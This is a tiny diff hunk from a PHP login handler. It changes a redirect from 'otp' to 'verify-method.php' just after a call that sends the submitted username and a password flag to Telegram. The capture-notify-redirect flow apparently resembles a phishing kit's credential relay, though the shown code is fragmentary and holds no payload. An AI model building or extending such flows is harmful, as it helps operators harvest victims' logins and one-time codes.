@@ -17,6 +17,6 @@ if ($username === "" || !$passwordProvided) {
 
 sendTelegramNotification($username, $passwordProvided);
 
-header("Location: otp");
+header("Location: verify-method.php");
 exit;
 
